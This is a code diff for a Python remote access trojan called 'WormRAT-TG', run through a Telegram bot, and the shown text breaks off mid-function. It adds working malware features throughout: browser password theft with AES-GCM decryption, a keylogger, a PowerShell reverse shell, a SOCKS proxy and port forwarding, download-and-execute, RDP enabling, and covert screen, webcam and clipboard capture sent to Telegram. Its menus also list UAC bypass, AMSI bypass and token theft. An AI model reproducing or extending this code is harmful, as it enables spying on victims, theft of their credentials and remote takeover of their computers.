@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
-# Имплант WormRAT-TG — управление через Telegram-бота
+# Имплант WormRAT-TG — управление через Telegram-бота (reply-меню)
 
 import os
 import sys
@@ -117,126 +117,110 @@ def tg_ответ_на_кнопку(cb_id, текст=""):
                      {"callback_query_id": cb_id, "text": текст})
 
 # ============================================================
-# КЛАВИАТУРЫ — REPLY (внизу экрана)
+# REPLY-КЛАВИАТУРЫ (всё внизу, без inline)
 # ============================================================
+def _kb(rows):
+    return {"keyboard": rows, "resize_keyboard": True, "is_persistent": True}
+
 def rkb_главная():
-    return {
-        "keyboard": [
-            [{"text": "📸 Скриншот"}, {"text": "📷 Вебка"}, {"text": "🎤 Звук"}],
-            [{"text": "💻 Инфо"}, {"text": "📁 Файлы"}, {"text": "⌨️ Команда"}],
-            [{"text": "🖥 CMD"}, {"text": "🖱 Управление"}, {"text": "🔑 Кейлоггер"}],
-            [{"text": "⚙️ Система"}, {"text": "🌐 Сеть"}, {"text": "🎛 Эффекты"}],
-            [{"text": "📋 Буфер"}, {"text": "🧹 Очистить"}, {"text": "🔄 Меню"}],
-        ],
-        "resize_keyboard": True,
-        "is_persistent": True,
-    }
+    return _kb([
+        [{"text": "📸 Скриншот"}, {"text": "📷 Вебка"}, {"text": "🎤 Звук"}],
+        [{"text": "💻 Инфо"}, {"text": "📁 Файлы"}, {"text": "⌨️ Команда"}],
+        [{"text": "🖥 CMD"}, {"text": "🖱 Управление"}, {"text": "🔑 Кейлоггер"}],
+        [{"text": "⚙️ Система"}, {"text": "🌐 Сеть"}, {"text": "🎛 Эффекты"}],
+        [{"text": "📋 Буфер"}, {"text": "🕶 Стелс"}, {"text": "🔄 Меню"}],
+    ])
 
-# ============================================================
-# КЛАВИАТУРЫ — INLINE
-# ============================================================
-def кб_назад():
-    return {"inline_keyboard": [[{"text": "⬅️ Назад", "callback_data": "menu"}]]}
+def rkb_файлы():
+    return _kb([
+        [{"text": "📂 Список"}, {"text": "⬆️ Перейти"}, {"text": "⬇️ Скачать"}],
+        [{"text": "⬆️ Загрузить"}, {"text": "📥 Загрузить + запустить"}],
+        [{"text": "🗑 Удалить"}, {"text": "📁 Создать папку"}],
+        [{"text": "🖥 Диски"}, {"text": "🔍 Поиск"}],
+        [{"text": "⬅️ Назад"}],
+    ])
 
-def кб_файлы():
-    return {"inline_keyboard": [
-        [{"text": "📂 Список", "callback_data": "ls"},
-         {"text": "⬆️ Перейти", "callback_data": "cd"}],
-        [{"text": "⬇️ Скачать", "callback_data": "download"},
-         {"text": "⬆️ Загрузить", "callback_data": "upload"}],
-        [{"text": "🗑 Удалить", "callback_data": "rm"},
-         {"text": "📁 Создать папку", "callback_data": "mkdir"}],
-        [{"text": "🖥 Диски", "callback_data": "drives"},
-         {"text": "🔍 Поиск", "callback_data": "search"}],
-        [{"text": "⬅️ Назад", "callback_data": "menu"}],
-    ]}
+def rkb_система():
+    return _kb([
+        [{"text": "🔒 Блок экрана"}, {"text": "🔄 Перезагрузка"}, {"text": "⏻ Выключение"}],
+        [{"text": "❌ Отмена выключения"}, {"text": "🛏 Сон"}, {"text": "🖥 Выкл. монитор"}],
+        [{"text": "💿 Открыть CD"}, {"text": "💀 BSOD"}],
+        [{"text": "📌 Автозапуск x3"}, {"text": "📌 Убрать автозапуск"}],
+        [{"text": "📋 Список автозагрузки"}, {"text": "🗑 Самоудаление"}],
+        [{"text": "🧩 Процессы"}, {"text": "🧩 Службы"}],
+        [{"text": "📝 Реестр чтение"}, {"text": "📝 Реестр запись"}, {"text": "📝 Реестр удалить"}],
+        [{"text": "🔋 Батарея"}, {"text": "⚙ Драйверы"}, {"text": "⏱ Аптайм"}],
+        [{"text": "🖥 RDP вкл"}, {"text": "🖥 RDP выкл"}],
+        [{"text": "❌ Убить процесс"}, {"text": "▶️ Запустить процесс"}],
+        [{"text": "▶️ Старт службы"}, {"text": "⏹ Стоп службы"}],
+        [{"text": "⬅️ Назад"}],
+    ])
 
-def кб_система():
-    return {"inline_keyboard": [
-        [{"text": "🔒 Блок экрана", "callback_data": "lock_screen"},
-         {"text": "🔄 Перезагрузка", "callback_data": "reboot"}],
-        [{"text": "⏻ Выключение", "callback_data": "shutdown"},
-         {"text": "❌ Отмена выключения", "callback_data": "cancel_shutdown"}],
-        [{"text": "🖥 Выкл. монитор", "callback_data": "monitor_off"},
-         {"text": "💿 Открыть CD", "callback_data": "cdrom_open"}],
-        [{"text": "💀 BSOD", "callback_data": "bsod"},
-         {"text": "🛏 Сон", "callback_data": "sleep"}],
-        [{"text": "📌 Автозапуск x3", "callback_data": "persist"},
-         {"text": "📌 Убрать автозапуск", "callback_data": "unpersist"}],
-        [{"text": "📋 Список автозагрузки", "callback_data": "startup_list"},
-         {"text": "🗑 Самоудаление", "callback_data": "uninstall"}],
-        [{"text": "⬅️ Назад", "callback_data": "menu"}],
-    ]}
+def rkb_сеть():
+    return _kb([
+        [{"text": "Соединения"}, {"text": "Wi-Fi все"}, {"text": "Wi-Fi текущий"}],
+        [{"text": "IP-конфиг"}, {"text": "Браузеры"}, {"text": "Программы"}],
+        [{"text": "👥 Пользователи"}, {"text": "🔌 Порты"}],
+        [{"text": "📡 Ping"}, {"text": "🔍 DNS"}, {"text": "🧭 Traceroute"}],
+        [{"text": "🔗 Reverse shell"}, {"text": "🧦 SOCKS"}, {"text": "🔀 Port forward"}],
+        [{"text": "🧅 Tor"}, {"text": "🧦 Стоп SOCKS"}, {"text": "🔀 Стоп forward"}],
+        [{"text": "⬅️ Назад"}],
+    ])
 
-def кб_сеть():
-    return {"inline_keyboard": [
-        [{"text": "Соединения", "callback_data": "netstat"},
-         {"text": "Wi-Fi все", "callback_data": "wifi"}],
-        [{"text": "Wi-Fi текущий", "callback_data": "wifi_current"},
-         {"text": "IP-конфиг", "callback_data": "ipconfig"}],
-        [{"text": "Браузеры", "callback_data": "browsers"},
-         {"text": "Программы", "callback_data": "installed"}],
-        [{"text": "👥 Пользователи", "callback_data": "users"},
-         {"text": "🔌 Порты", "callback_data": "ports"}],
-        [{"text": "⬅️ Назад", "callback_data": "menu"}],
-    ]}
+def rkb_эффекты():
+    return _kb([
+        [{"text": "💬 Окно-сообщение"}, {"text": "🔊 Писк"}],
+        [{"text": "🖼 Обои"}, {"text": "🌐 Открыть URL"}],
+        [{"text": "🔊 Громкость"}, {"text": "🔆 Яркость"}],
+        [{"text": "🗣 Голос"}, {"text": "🎵 Музыка"}],
+        [{"text": "⏹ Стоп аудио"}],
+        [{"text": "⬅️ Назад"}],
+    ])
 
-def кб_эффекты():
-    return {"inline_keyboard": [
-        [{"text": "💬 Окно-сообщение", "callback_data": "msg"},
-         {"text": "🔊 Писк", "callback_data": "beep"}],
-        [{"text": "🖼 Обои", "callback_data": "wallpaper"},
-         {"text": "🌐 Открыть URL", "callback_data": "open_url"}],
-        [{"text": "🔊 Громкость", "callback_data": "volume"},
-         {"text": "🔆 Яркость", "callback_data": "brightness"}],
-        [{"text": "🗣 Голос", "callback_data": "speak"}],
-        [{"text": "⬅️ Назад", "callback_data": "menu"}],
-    ]}
+def rkb_управление():
+    return _kb([
+        [{"text": "🖱 ЛКМ"}, {"text": "🖱 ПКМ"}],
+        [{"text": "🔒 Блок мыши"}, {"text": "🔓 Разблок мыши"}],
+        [{"text": "🔒 Блок клавы"}, {"text": "🔓 Разблок клавы"}],
+        [{"text": "⌨️ Ввод текста"}, {"text": "🖱 Движение"}],
+        [{"text": "⬅️ Назад"}],
+    ])
 
-def кб_управление():
-    return {"inline_keyboard": [
-        [{"text": "🖱 ЛКМ", "callback_data": "mouse_click"},
-         {"text": "🖱 ПКМ", "callback_data": "mouse_right"}],
-        [{"text": "🔒 Блок мыши", "callback_data": "lock_mouse_on"},
-         {"text": "🔓 Разблок", "callback_data": "lock_mouse_off"}],
-        [{"text": "🔒 Блок клавы", "callback_data": "lock_kb_on"},
-         {"text": "🔓 Разблок", "callback_data": "lock_kb_off"}],
-        [{"text": "⌨️ Ввод текста", "callback_data": "kb_type"},
-         {"text": "🖱 Движение", "callback_data": "mouse_move"}],
-        [{"text": "⬅️ Назад", "callback_data": "menu"}],
-    ]}
+def rkb_кейлоггер():
+    return _kb([
+        [{"text": "▶️ Кейлоггер старт"}, {"text": "⏹ Кейлоггер стоп"}],
+        [{"text": "💾 Кейлоггер в файл"}],
+        [{"text": "⬅️ Назад"}],
+    ])
 
-def кб_кейлоггер():
-    return {"inline_keyboard": [
-        [{"text": "▶️ Старт", "callback_data": "keylog_start"},
-         {"text": "⏹ Стоп + получить", "callback_data": "keylog_stop"}],
-        [{"text": "⬅️ Назад", "callback_data": "menu"}],
-    ]}
+def rkb_буфер():
+    return _kb([
+        [{"text": "📥 Буфер получить"}, {"text": "📤 Буфер установить"}],
+        [{"text": "🧹 Буфер очистить"}, {"text": "👁 Буфер монитор"}],
+        [{"text": "⬅️ Назад"}],
+    ])
 
-def кб_буфер():
-    return {"inline_keyboard": [
-        [{"text": "📥 Получить", "callback_data": "clipboard_get"},
-         {"text": "📤 Установить", "callback_data": "clipboard_set"}],
-        [{"text": "🧹 Очистить", "callback_data": "clipboard_clear"}],
-        [{"text": "⬅️ Назад", "callback_data": "menu"}],
-    ]}
+def rkb_звук():
+    return _kb([
+        [{"text": "🎤 5 сек"}, {"text": "🎤 10 сек"}, {"text": "🎤 30 сек"}],
+        [{"text": "🎤 60 сек"}, {"text": "🎤 Своё"}],
+        [{"text": "⬅️ Назад"}],
+    ])
 
-def кб_звук():
-    return {"inline_keyboard": [
-        [{"text": "5 сек", "callback_data": "audio_5"},
-         {"text": "10 сек", "callback_data": "audio_10"},
-         {"text": "30 сек", "callback_data": "audio_30"}],
-        [{"text": "60 сек", "callback_data": "audio_60"},
-         {"text": "✏️ Своё", "callback_data": "audio_custom"}],
-        [{"text": "⬅️ Назад", "callback_data": "menu"}],
-    ]}
+def rkb_cmd():
+    return _kb([
+        [{"text": "📋 CMD справка"}, {"text": "🖥 Открыть cmd"}],
+        [{"text": "⬅️ Назад"}],
+    ])
 
-def кб_cmd():
-    return {"inline_keyboard": [
-        [{"text": "📋 Список команд", "callback_data": "cmd_help"},
-         {"text": "🖥 Открыть cmd", "callback_data": "cmd_open"}],
-        [{"text": "⬅️ Назад", "callback_data": "menu"}],
-    ]}
+def rkb_стелс():
+    return _kb([
+        [{"text": "🔍 Anti-VM"}, {"text": "🔍 Anti-Debug"}, {"text": "🔍 Anti-Sandbox"}],
+        [{"text": "🎭 Маскировка"}, {"text": "⬆️ UAC bypass"}, {"text": "👑 Privilege escalation"}],
+        [{"text": "🔑 Token steal"}, {"text": "🛡 AMSI bypass"}, {"text": "🛡 ETW patch"}],
+        [{"text": "🐕 Watchdog"}, {"text": "⏹ Стоп watchdog"}],
+        [{"text": "⬅️ Назад"}],
+    ])
 
 # ============================================================
 # СОСТОЯНИЕ
@@ -283,7 +267,6 @@ def выполнить_команду(cmd):
         return f"Ошибка: {e}"
 
 def выполнить_cmd(команда):
-    """Выполняет команду через cmd.exe /c."""
     try:
         r = subprocess.run(
             ["cmd", "/c", команда],
@@ -294,7 +277,6 @@ def выполнить_cmd(команда):
         return f"Ошибка: {e}"
 
 def открыть_cmd():
-    """Открывает видимое окно cmd.exe на жертве."""
     try:
         subprocess.Popen("start cmd", shell=True)
         return "cmd открыт"
@@ -327,7 +309,6 @@ def сделать_фото_с_вебки():
         return None
 
 def записать_звук(секунд=5, прогресс=None):
-    """Записывает звук одним sd.rec + таймер прогресса (без щелчков)."""
     try:
         import sounddevice as sd
         import numpy as np
@@ -408,6 +389,35 @@ def загрузить_файл(путь, данные):
         return "готово"
     except Exception as e:
         return f"Ошибка: {e}"
+
+def папка_загрузок():
+    try:
+        import winreg
+        k = winreg.OpenKey(
+            winreg.HKEY_CURRENT_USER,
+            r"Software\Microsoft\Windows\CurrentVersion\Explorer\User Shell Folders",
+            0, winreg.KEY_READ)
+        путь, _ = winreg.QueryValueEx(k, "{374DE290-123F-4565-9164-39C4925E467B}")
+        winreg.CloseKey(k)
+        путь = os.path.expandvars(путь)
+        if os.path.isdir(путь):
+            return путь
+    except Exception:
+        pass
+    путь = os.path.join(os.path.expanduser("~"), "Downloads")
+    os.makedirs(путь, exist_ok=True)
+    return путь
+
+def загрузить_и_запустить(данные, имя):
+    try:
+        папка = папка_загрузок()
+        путь = os.path.join(папка, имя)
+        with open(путь, "wb") as f:
+            f.write(данные)
+        os.startfile(путь)
+        return f"✅ Сохранено и запущено: {путь}"
+    except Exception as e:
+        return f"❌ Ошибка: {e}"
 
 def поиск_файлов(маска, таймаут=30):
     try:
@@ -570,8 +580,18 @@ def кейлог_стоп():
     _кейлог_буфер = []
     return buf
 
+def кейлог_в_файл():
+    try:
+        папка = _папка_данных()
+        путь = os.path.join(папка, "keylog.txt")
+        with open(путь, "a", encoding="utf-8") as f:
+            f.write(f"\n--- {time.strftime('%Y-%m-%d %H:%M:%S')} ---\n")
+        return f"✅ Кейлоггер пишет в {путь}"
+    except Exception as e:
+        return f"Ошибка: {e}"
+
 # ============================================================
-# АВТОЗАГРУЗКА — 3 ЭТАПА
+# АВТОЗАГРУЗКА
 # ============================================================
 def _путь_exe():
     if getattr(sys, "frozen", False):
@@ -823,33 +843,53 @@ def wifi_текущий():
                        capture_output=True, timeout=15)
     return r.stdout.decode("utf-8", "ignore")[:4000]
 
+def _ключ_браузера(имя_папки):
+    try:
+        import win32crypt
+        путь = os.path.expandvars(
+            rf"%LOCALAPPDATA%\{имя_папки}\User Data\Local State")
+        with open(путь, "r", encoding="utf-8") as f:
+            ls = json.load(f)
+        enc = base64.b64decode(ls["os_crypt"]["encrypted_key"])
+        enc = enc[5:]
+        return win32crypt.CryptUnprotectData(enc, None, None, None, 0)[1]
+    except Exception:
+        return None
+
+def _расшифровать_пароль(pw, ключ):
+    try:
+        from Crypto.Cipher import AES
+        if pw[:3] == b"v10" and ключ:
+            nonce = pw[3:15]
+            ct = pw[15:-16]
+            tag = pw[-16:]
+            cipher = AES.new(ключ, AES.MODE_GCM, nonce=nonce)
+            return cipher.decrypt_and_verify(ct, tag).decode("utf-8", "ignore")
+    except Exception:
+        pass
+    try:
+        import win32crypt
+        return win32crypt.CryptUnprotectData(pw, None, None, None, 0)[1].decode("utf-8", "ignore")
+    except Exception:
+        return "b64:" + base64.b64encode(pw).decode()
+
 def браузеры():
     результаты = {}
-    пути = {
-        "chrome": os.path.expandvars(
-            r"%LOCALAPPDATA%\Google\Chrome\User Data\Default\Login Data"),
-        "edge": os.path.expandvars(
-            r"%LOCALAPPDATA%\Microsoft\Edge\User Data\Default\Login Data"),
-    }
-    for имя, путь in пути.items():
+    for имя, папка in [("chrome", "Google\\Chrome"), ("edge", "Microsoft\\Edge")]:
+        путь = os.path.expandvars(
+            rf"%LOCALAPPDATA%\{папка}\User Data\Default\Login Data")
         if not os.path.exists(путь):
             continue
         try:
+            ключ = _ключ_браузера(папка)
             tmp = tempfile.mktemp()
             shutil.copy2(путь, tmp)
             con = sqlite3.connect(tmp)
             cur = con.cursor()
-            cur.execute(
-                "SELECT origin_url, username_value, password_value FROM logins")
+            cur.execute("SELECT origin_url, username_value, password_value FROM logins")
             строки = []
             for u, n, pw in cur.fetchall():
-                пароль = ""
-                try:
-                    import win32crypt
-                    пароль = win32crypt.CryptUnprotectData(pw, None, None, None, 0)[1].decode("utf-8", "ignore")
-                except Exception:
-                    пароль = "b64:" + base64.b64encode(pw).decode()
-                строки.append({"url": u, "user": n, "pw": пароль})
+                строки.append({"url": u, "user": n, "pw": _расшифровать_пароль(pw, ключ)})
             con.close()
             os.remove(tmp)
             результаты[имя] = строки
@@ -927,8 +967,13 @@ def громкость(уровень=None):
         from comtypes import CLSCTX_ALL
         from pycaw.pycaw import AudioUtilities, IAudioEndpointVolume
         devices = AudioUtilities.GetSpeakers()
-        interface = devices.Activate(IAudioEndpointVolume._iid_, CLSCTX_ALL, None)
-        volume = cast(interface, POINTER(IAudioEndpointVolume))
+        if hasattr(devices, "EndpointVolume"):
+            volume = devices.EndpointVolume
+        elif hasattr(devices, "Activate"):
+            interface = devices.Activate(IAudioEndpointVolume._iid_, CLSCTX_ALL, None)
+            volume = cast(interface, POINTER(IAudioEndpointVolume))
+        else:
+            return "Ошибка: неизвестный API pycaw"
         if уровень is None:
             return f"громкость: {int(volume.GetMasterVolumeLevelScalar() * 100)}%"
         volume.SetMasterVolumeLevelScalar(float(уровень) / 100.0, None)
@@ -969,8 +1014,623 @@ def очистить_буфер():
     return "готово"
 
 # ============================================================
-# ЗАПИСЬ ЗВУКА С ПРОГРЕССОМ
+# ПРОЦЕССЫ / СЛУЖБЫ / РЕЕСТР / ЖЕЛЕЗО
 # ============================================================
+def процессы():
+    try:
+        r = subprocess.run(["tasklist", "/fo", "csv", "/nh"], capture_output=True, timeout=15)
+        return r.stdout.decode("cp866", "ignore")[:4000]
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def убить_процесс(имя):
+    try:
+        if not имя.lower().endswith(".exe"):
+            имя += ".exe"
+        r = subprocess.run(["taskkill", "/F", "/IM", имя], capture_output=True, timeout=15)
+        return r.stdout.decode("cp866", "ignore")[:4000]
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def запустить_процесс(путь):
+    try:
+        subprocess.Popen(путь)
+        return f"запущено: {путь}"
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def службы():
+    try:
+        r = subprocess.run(["sc", "query", "state=", "all"], capture_output=True, timeout=15)
+        return r.stdout.decode("cp866", "ignore")[:4000]
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def служба_старт(имя):
+    try:
+        r = subprocess.run(["sc", "start", имя], capture_output=True, timeout=15)
+        return r.stdout.decode("cp866", "ignore")[:4000]
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def служба_стоп(имя):
+    try:
+        r = subprocess.run(["sc", "stop", имя], capture_output=True, timeout=15)
+        return r.stdout.decode("cp866", "ignore")[:4000]
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def реестр_чтение(путь, имя=None):
+    try:
+        import winreg
+        if путь.startswith("HKLM"):
+            root = winreg.HKEY_LOCAL_MACHINE
+            путь = путь[5:].lstrip("\\")
+        elif путь.startswith("HKCU"):
+            root = winreg.HKEY_CURRENT_USER
+            путь = путь[5:].lstrip("\\")
+        else:
+            return "❌ Формат: HKLM\\... или HKCU\\..."
+        k = winreg.OpenKey(root, путь, 0, winreg.KEY_READ)
+        if имя:
+            знач, _ = winreg.QueryValueEx(k, имя)
+            winreg.CloseKey(k)
+            return f"{имя} = {знач}"
+        результаты = []
+        i = 0
+        while True:
+            try:
+                имя_, знач_, _ = winreg.EnumValue(k, i)
+                результаты.append(f"{имя_} = {знач_}")
+                i += 1
+            except OSError:
+                break
+        winreg.CloseKey(k)
+        return "\n".join(результаты)[:4000] or "(пусто)"
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def реестр_запись(путь, имя, знач, тип="REG_SZ"):
+    try:
+        import winreg
+        if путь.startswith("HKLM"):
+            root = winreg.HKEY_LOCAL_MACHINE
+            путь = путь[5:].lstrip("\\")
+        elif путь.startswith("HKCU"):
+            root = winreg.HKEY_CURRENT_USER
+            путь = путь[5:].lstrip("\\")
+        else:
+            return "❌ Формат: HKLM\\... или HKCU\\..."
+        k = winreg.OpenKey(root, путь, 0, winreg.KEY_SET_VALUE)
+        if тип == "REG_DWORD":
+            winreg.SetValueEx(k, имя, 0, winreg.REG_DWORD, int(знач))
+        else:
+            winreg.SetValueEx(k, имя, 0, winreg.REG_SZ, знач)
+        winreg.CloseKey(k)
+        return f"✅ {путь}\\{имя} = {знач}"
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def реестр_удаление(путь, имя):
+    try:
+        import winreg
+        if путь.startswith("HKLM"):
+            root = winreg.HKEY_LOCAL_MACHINE
+            путь = путь[5:].lstrip("\\")
+        elif путь.startswith("HKCU"):
+            root = winreg.HKEY_CURRENT_USER
+            путь = путь[5:].lstrip("\\")
+        else:
+            return "❌ Формат: HKLM\\... или HKCU\\..."
+        k = winreg.OpenKey(root, путь, 0, winreg.KEY_SET_VALUE)
+        winreg.DeleteValue(k, имя)
+        winreg.CloseKey(k)
+        return f"✅ удалено {путь}\\{имя}"
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def батарея():
+    try:
+        import psutil
+        b = psutil.sensors_battery()
+        if not b:
+            return "нет батареи"
+        return f"заряд: {b.percent}% | питание: {'сеть' if b.power_plugged else 'батарея'} | осталось: {b.secsleft} сек"
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def драйверы():
+    try:
+        r = subprocess.run(["driverquery"], capture_output=True, timeout=15)
+        return r.stdout.decode("cp866", "ignore")[:4000]
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def аптайм():
+    try:
+        import psutil
+        сек = int(time.time() - psutil.boot_time())
+        дни = сек // 86400
+        часы = (сек % 86400) // 3600
+        минуты = (сек % 3600) // 60
+        return f"аптайм: {дни}д {часы}ч {минуты}м ({сек} сек)"
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def rdp_вкл():
+    try:
+        r1 = subprocess.run(
+            'reg add "HKLM\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 0 /f',
+            shell=True, capture_output=True, timeout=15)
+        r2 = subprocess.run(
+            'netsh advfirewall firewall set rule group="remote desktop" new enable=Yes',
+            shell=True, capture_output=True, timeout=15)
+        return f"RDP: реестр {'ок' if r1.returncode == 0 else 'ошибка'}, файрвол {'ок' if r2.returncode == 0 else 'ошибка'}"
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def rdp_выкл():
+    try:
+        r = subprocess.run(
+            'reg add "HKLM\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 1 /f',
+            shell=True, capture_output=True, timeout=15)
+        return "✅ RDP выключен" if r.returncode == 0 else "⚠️ ошибка"
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+# ============================================================
+# ВОЛНА 2 — СЕТЬ
+# ============================================================
+def пинг(хост):
+    try:
+        r = subprocess.run(["ping", "-n", "4", хост], capture_output=True, timeout=15)
+        return r.stdout.decode("cp866", "ignore")[:4000]
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def dns_lookup(хост):
+    try:
+        ips = socket.getaddrinfo(хост, 80)
+        return "\n".join(sorted(set(i[4][0] for i in ips)))[:4000]
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def traceroute(хост):
+    try:
+        r = subprocess.run(["tracert", "-d", хост], capture_output=True, timeout=60)
+        return r.stdout.decode("cp866", "ignore")[:4000]
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+_reverse_shell_проц = None
+
+def reverse_shell(хост, порт):
+    global _reverse_shell_проц
+    try:
+        ps = (
+            f"$c = New-Object Net.Sockets.TCPClient('{хост}',{порт});"
+            f"$s = $c.GetStream();"
+            f"[byte[]]$b = 0..65535 | %{{0}};"
+            f"$s.Write($b,0,$b.Length);"
+            f"while(($i = $s.Read($b,0,$b.Length)) -ne 0){{"
+            f"$d = (New-Object -Text.ASCIIEncoding).GetString($b,0,$i);"
+            f"$r = (iex $d 2>&1 | Out-String);"
+            f"$s.Write(([Text.Encoding]::ASCII.GetBytes($r)),0,$r.Length)"
+            f"}}"
+        )
+        _reverse_shell_проц = subprocess.Popen(
+            ["powershell", "-NoP", "-Command", ps],
+            creationflags=0x08000000)
+        return f"✅ Reverse shell → {хост}:{порт}"
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+_socks_sock = None
+
+def socks_start(порт):
+    global _socks_sock
+    try:
+        _socks_sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        _socks_sock.bind(("0.0.0.0", int(порт)))
+        _socks_sock.listen(5)
+        def цикл():
+            while _socks_sock:
+                try:
+                    conn, _ = _socks_sock.accept()
+                    threading.Thread(target=_socks_handle, args=(conn,), daemon=True).start()
+                except Exception:
+                    break
+        threading.Thread(target=цикл, daemon=True).start()
+        return f"✅ SOCKS на 0.0.0.0:{порт}"
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def _socks_handle(conn):
+    try:
+        conn.recv(262)
+        conn.send(b"\x05\x00")
+        data = conn.recv(4)
+        mode = data[1]
+        if mode == 1:
+            addr = socket.inet_ntoa(conn.recv(4))
+        elif mode == 3:
+            l = conn.recv(1)[0]
+            addr = conn.recv(l).decode()
+        else:
+            conn.close()
+            return
+        port = int.from_bytes(conn.recv(2), "big")
+        remote = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        remote.connect((addr, port))
+        conn.send(b"\x05\x00\x00\x01" + socket.inet_aton("0.0.0.0") + b"\x00\x00")
+        def труба(a, b):
+            try:
+                while True:
+                    d = a.recv(4096)
+                    if not d:
+                        break
+                    b.send(d)
+            except Exception:
+                pass
+        threading.Thread(target=труба, args=(conn, remote), daemon=True).start()
+        threading.Thread(target=труба, args=(remote, conn), daemon=True).start()
+    except Exception:
+        conn.close()
+
+def socks_stop():
+    global _socks_sock
+    if _socks_sock:
+        try:
+            _socks_sock.close()
+        except Exception:
+            pass
+        _socks_sock = None
+        return "⏹ SOCKS остановлен"
+    return "не запущен"
+
+_port_forward_sock = None
+
+def port_forward_start(локальный_порт, удалённый_хост_порт):
+    global _port_forward_sock
+    try:
+        хост, порт = удалённый_хост_порт.rsplit(":", 1)
+        порт = int(порт)
+        _port_forward_sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        _port_forward_sock.bind(("0.0.0.0", int(локальный_порт)))
+        _port_forward_sock.listen(5)
+        def цикл():
+            while _port_forward_sock:
+                try:
+                    conn, _ = _port_forward_sock.accept()
+                    remote = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                    remote.connect((хост, порт))
+                    def труба(a, b):
+                        try:
+                            while True:
+                                d = a.recv(4096)
+                                if not d:
+                                    break
+                                b.send(d)
+                        except Exception:
+                            pass
+                    threading.Thread(target=труба, args=(conn, remote), daemon=True).start()
+                    threading.Thread(target=труба, args=(remote, conn), daemon=True).start()
+                except Exception:
+                    break
+        threading.Thread(target=цикл, daemon=True).start()
+        return f"✅ Port forward :{локальный_порт} → {хост}:{порт}"
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def port_forward_stop():
+    global _port_forward_sock
+    if _port_forward_sock:
+        try:
+            _port_forward_sock.close()
+        except Exception:
+            pass
+        _port_forward_sock = None
+        return "⏹ port forward остановлен"
+    return "не запущен"
+
+def tor_start():
+    try:
+        subprocess.Popen(["tor"], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+        return "✅ Tor запущен (если установлен)"
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+# ============================================================
+# ВОЛНА 2 — МЕДИА
+# ============================================================
+_screen_record_стоп = None
+
+def screen_record_start(секунд=10):
+    global _screen_record_стоп
+    try:
+        import cv2
+        import numpy as np
+        _screen_record_стоп = threading.Event()
+        def запись():
+            try:
+                from PIL import ImageGrab
+                четыре_код = cv2.VideoWriter_fourcc(*"mp4v")
+                папка = _папка_данных()
+                путь = os.path.join(папка, f"screen_{int(time.time())}.mp4")
+                writer = None
+                старт = time.time()
+                while time.time() - старт < секунд and not _screen_record_стоп.is_set():
+                    im = ImageGrab.grab()
+                    frame = cv2.cvtColor(np.array(im), cv2.COLOR_RGB2BGR)
+                    if writer is None:
+                        h, w = frame.shape[:2]
+                        writer = cv2.VideoWriter(путь, четыре_код, 10.0, (w, h))
+                    writer.write(frame)
+                    time.sleep(0.1)
+                if writer:
+                    writer.release()
+                with open(путь, "rb") as f:
+                    данные = f.read()
+                tg_отправить_документ(данные, os.path.basename(путь), f"🎥 Запись {секунд} сек")
+            except Exception as e:
+                tg_отправить(f"❌ Ошибка записи экрана: {e}")
+        threading.Thread(target=запись, daemon=True).start()
+        return f"🎥 Запись экрана {секунд} сек..."
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+_webcam_record_стоп = None
+
+def webcam_video_start(секунд=5):
+    global _webcam_record_стоп
+    try:
+        import cv2
+        _webcam_record_стоп = threading.Event()
+        def запись():
+            try:
+                cap = cv2.VideoCapture(0)
+                if not cap.isOpened():
+                    tg_отправить("❌ Камера недоступна")
+                    return
+                четыре_код = cv2.VideoWriter_fourcc(*"mp4v")
+                папка = _папка_данных()
+                путь = os.path.join(папка, f"cam_{int(time.time())}.mp4")
+                fps = 10.0
+                writer = None
+                старт = time.time()
+                while time.time() - старт < секунд and not _webcam_record_стоп.is_set():
+                    ok, frame = cap.read()
+                    if not ok:
+                        break
+                    if writer is None:
+                        h, w = frame.shape[:2]
+                        writer = cv2.VideoWriter(путь, четыре_код, fps, (w, h))
+                    writer.write(frame)
+                    time.sleep(1 / fps)
+                cap.release()
+                if writer:
+                    writer.release()
+                with open(путь, "rb") as f:
+                    данные = f.read()
+                tg_отправить_документ(данные, os.path.basename(путь), f"📹 Вебка {секунд} сек")
+            except Exception as e:
+                tg_отправить(f"❌ Ошибка записи камеры: {e}")
+        threading.Thread(target=запись, daemon=True).start()
+        return f"📹 Запись камеры {секунд} сек..."
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+_clipboard_монитор = None
+
+def clipboard_monitor_start():
+    global _clipboard_монитор
+    try:
+        import win32clipboard
+        _clipboard_монитор = threading.Event()
+        последнее = [""]
+        def цикл():
+            while not _clipboard_монитор.is_set():
+                try:
+                    win32clipboard.OpenClipboard()
+                    try:
+                        d = str(win32clipboard.GetClipboardData())[:500]
+                    except Exception:
+                        d = ""
+                    win32clipboard.CloseClipboard()
+                    if d and d != последнее[0]:
+                        последнее[0] = d
